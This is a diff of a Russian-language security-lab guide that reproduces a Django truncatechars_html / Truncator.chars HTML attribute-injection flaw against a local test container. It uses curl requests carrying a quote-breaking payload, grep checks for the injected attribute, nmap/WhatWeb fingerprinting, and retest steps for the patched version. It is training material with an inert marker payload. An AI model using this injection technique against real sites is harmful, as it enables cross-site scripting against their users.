@@ -67,9 +67,8 @@ Burp Suite (необязательно) и OWASP ZAP (необязательно
 Откройте приложение в отдельном профиле браузера Kali под тестовой учётной записью. Просмотрите страницу и Network history, чтобы определить, какие ответы содержат пользовательские preview/summary. Затем проверьте доступность страницы LAB-12:
 
 ```bash
-export LAB_BASE='http://127.0.0.1:8001'
 curl -sS -i --cookie reader.cookies \
-  "$LAB_BASE/_lab/cve/django-truncatechars-html/"
+  "http://127.0.0.1:8001/_lab/cve/django-truncatechars-html/"
 ```
 
 Параметры:
@@ -85,7 +84,7 @@ curl -sS -i --cookie reader.cookies \
 curl -sS --get --cookie reader.cookies \
   --data-urlencode 'text=x" data-lab-xss="1' \
   --data-urlencode 'limit=18' \
-  "$LAB_BASE/_lab/cve/django-truncatechars-html/" \
+  "http://127.0.0.1:8001/_lab/cve/django-truncatechars-html/" \
   -o lab12-response.html
 
 grep -F '<div id="lab-preview" data-preview="x" data-lab-xss="1">' lab12-response.html
@@ -106,7 +105,7 @@ grep -F 'data-django-version="6.1.3"' lab12-response.html
 curl -sS --get --cookie reader.cookies \
   --data-urlencode 'text=ordinary-preview' \
   --data-urlencode 'limit=18' \
-  "$LAB_BASE/_lab/cve/django-truncatechars-html/" \
+  "http://127.0.0.1:8001/_lab/cve/django-truncatechars-html/" \
   -o lab12-control.html
 
 grep -F '<div id="lab-preview" data-preview="ordinary-preview">' lab12-control.html
@@ -127,7 +126,7 @@ curl -sS --get --cookie reader.cookies \\
   --data-urlencode 'text=x" data-lab-xss="1' \\
   --data-urlencode 'limit=18' \\
   --data-urlencode 'method=truncator' \\
-  "$LAB_BASE/_lab/cve/django-truncatechars-html/" \\
+  "http://127.0.0.1:8001/_lab/cve/django-truncatechars-html/" \\
   -o lab12-truncator-response.html
 
 grep -F '<div id="lab-preview" data-preview="x" data-lab-xss="1">' lab12-truncator-response.html
@@ -240,64 +239,46 @@ docker compose -f compose.yaml -f compose.vulnerable.yaml up -d --build
 - [CVE record CVE-2026-115868](https://www.cve.org/CVERecord?id=CVE-2026-115868) — CNA CVSS metrics: 6.1 (CVSS 3.1) и 5.1 (CVSS 4.0); vector и оценка относятся к upstream CVE, а не к локальному reader-only fixture.
 - [Официальный patch Django 6.1 для CVE-2026-115868](https://github.com/django/django/commit/7cf220a2486a7c5944893818bad9a6bbaebc48df) — экранирование финального text chunk и регрессионный тест.
 
-## Приложение A — разбор команд
+## Приложение A. Полное CLI-воспроизведение без shell-переменных
 
-Все команды ниже выполняются в терминале Kali после подготовки отдельной reader-сессии по KALI-QUICKSTART. Команды не обращаются к внешним адресам.
+### A.1 Разведка и версия Django
 
 ```bash
-curl -sS --get --cookie reader.cookies \
-  --data-urlencode 'text=x" data-lab-xss="1' \
-  --data-urlencode 'limit=18' \
-  "$LAB_BASE/_lab/cve/django-truncatechars-html/" \
-  -o lab12-response.html
-grep -F '<div id="lab-preview" data-preview="x" data-lab-xss="1">' lab12-response.html
-grep -F 'data-django-version="6.1.3"' lab12-response.html
+curl -sS -i http://127.0.0.1:8001/
+curl -sS http://127.0.0.1:8001/ | grep -Ein 'preview|truncate|description|comment|title'
 ```
 
-`curl` отправляет аутентифицированный GET и сохраняет только тело ответа; `grep -F` проверяет точный HTML-маркер и версию зависимости. Ненулевой код возврата grep означает, что ожидаемый фрагмент не найден и положительный результат не подтверждён.
+Изолированный endpoint проверяет два upstream API Django. Он не доказывает, что пользовательский preview приложения вызывает эти API.
 
-```bash
-curl -sS --get --cookie reader.cookies \\
-  --data-urlencode 'text=x" data-lab-xss="1' \\
-  --data-urlencode 'limit=18' \\
-  --data-urlencode 'method=truncator' \\
-  "$LAB_BASE/_lab/cve/django-truncatechars-html/" \\
-  -o lab12-truncator-response.html
-grep -F '<div id="lab-preview" data-preview="x" data-lab-xss="1">' lab12-truncator-response.html
-```
-
-Для второго запроса `method=truncator` переключает fixture на `Truncator.chars(html=True)`; `-o` сохраняет ответ отдельно, а `grep -F` ищет буквальный sibling-атрибут. В паре с первым запросом это подтверждает обе API-поверхности, указанные в upstream advisory.
-
-
-## Приложение B. CLI-разведка preview-функции и граничный XSS PoC
-
-```bash
-export LAB_HOST='127.0.0.1'
-export LAB_BASE="http://$LAB_HOST:8001"
-nmap -n -Pn -sT -sV -p 8001 "$LAB_HOST"
-whatweb -a 1 "$LAB_BASE/"
-curl -sS "$LAB_BASE/" -o lab12-index.html
-grep -Ein 'preview|truncate|description|comment|title|search' lab12-index.html
-Run the version check in PowerShell on the Docker host, from the repository root (not in the separate Kali VM):
+На Docker-хосте:
 
 ```powershell
 docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -c "import django; print('Django:', django.get_version())"
 ```
 
-This reports the dependency version used by the target container, not the Kali host.
-curl -sS --get --cookie reader.cookies \
-  --data-urlencode 'text=x" data-lab-xss="1' \
-  --data-urlencode 'limit=18' \
-  "$LAB_BASE/_lab/cve/django-truncatechars-html/" -o lab12-filter.html
+### A.2 Граничный PoC для truncatechars_html filter
+
+```bash
+curl -sS --get --cookie reader.cookies --data-urlencode 'text=x" data-lab-xss="1' --data-urlencode 'limit=18' http://127.0.0.1:8001/_lab/cve/django-truncatechars-html/ -o lab12-filter.html
 grep -F '<div id="lab-preview" data-preview="x" data-lab-xss="1">' lab12-filter.html
-curl -sS --get --cookie reader.cookies \
-  --data-urlencode 'text=x" data-lab-xss="1' \
-  --data-urlencode 'limit=18' \
-  --data-urlencode 'method=truncator' \
-  "$LAB_BASE/_lab/cve/django-truncatechars-html/" -o lab12-truncator.html
-grep -F '<div id="lab-preview" data-preview="x" data-lab-xss="1">' lab12-truncator.html
 ```
 
-Nmap/WhatWeb выполняют fingerprint; `grep` ищет пользовательские preview-поверхности. Внешнее обнаружение маршрута должно опираться на фактическую навигацию/HTTP history; специальный `/_lab/` endpoint изолирует upstream Django API и не доказывает, что штатная бизнес-функция использует этот путь. Версия Django читается внутри контейнера `web`, а не в Kali. `curl --get --cookie` отправляет аутентифицированный GET; `--data-urlencode` кодирует граничный ввод; `-o` сохраняет HTML.
+### A.3 Граничный PoC для Truncator.chars(html=True)
 
-Оба режима должны сформировать отдельный атрибут `data-lab-xss="1"` на уязвимой версии. Это инертный DOM marker, не выполнение JavaScript. Для browser-level проверки откройте ответ только в локальном тестовом контексте и проверьте DOM в DevTools. Важно: `Truncator.chars(html=True)` возвращает обычную строку; fixture отдельно применяет `mark_safe`, моделируя доверие вызывающего к HTML-aware результату. Не утверждайте, что сам метод возвращает SafeString. Retest на исправленной поддерживаемой Django security-версии: кавычка экранируется, sibling-атрибут отсутствует в обоих режимах, штатный preview продолжает отображаться.
+```bash
+curl -sS --get --cookie reader.cookies --data-urlencode 'text=x" data-lab-xss="1' --data-urlencode 'limit=18' --data-urlencode 'method=truncator' http://127.0.0.1:8001/_lab/cve/django-truncatechars-html/ -o lab12-truncator.html
+grep -F '<div id="lab-preview" data-preview="x" data-lab-xss="1">' lab12-truncator.html
+sha256sum lab12-filter.html lab12-truncator.html
+```
+
+Оба ответа на уязвимой версии должны содержать отдельный атрибут `data-lab-xss="1"`. Это inert DOM marker, не выполнение JavaScript. `Truncator.chars(html=True)` возвращает обычную строку; fixture отдельно применяет `mark_safe`, моделируя ошибочное доверие вызывающего к HTML-aware результату.
+
+### A.4 Retest исправленной версии
+
+```powershell
+docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python scripts/security/verify_lab12_fixed_django.py
+curl.exe -sS -i --get --data-urlencode 'text=x" data-lab-xss="1' --data-urlencode 'limit=18' http://127.0.0.1:8000/_lab/cve/django-truncatechars-html/
+```
+
+Проверка должна подтвердить исправленную upstream-версию и отсутствие sibling-атрибута в обоих режимах. HTTP 404 на защищённом профиле подтверждает только изоляцию учебного маршрута.
+
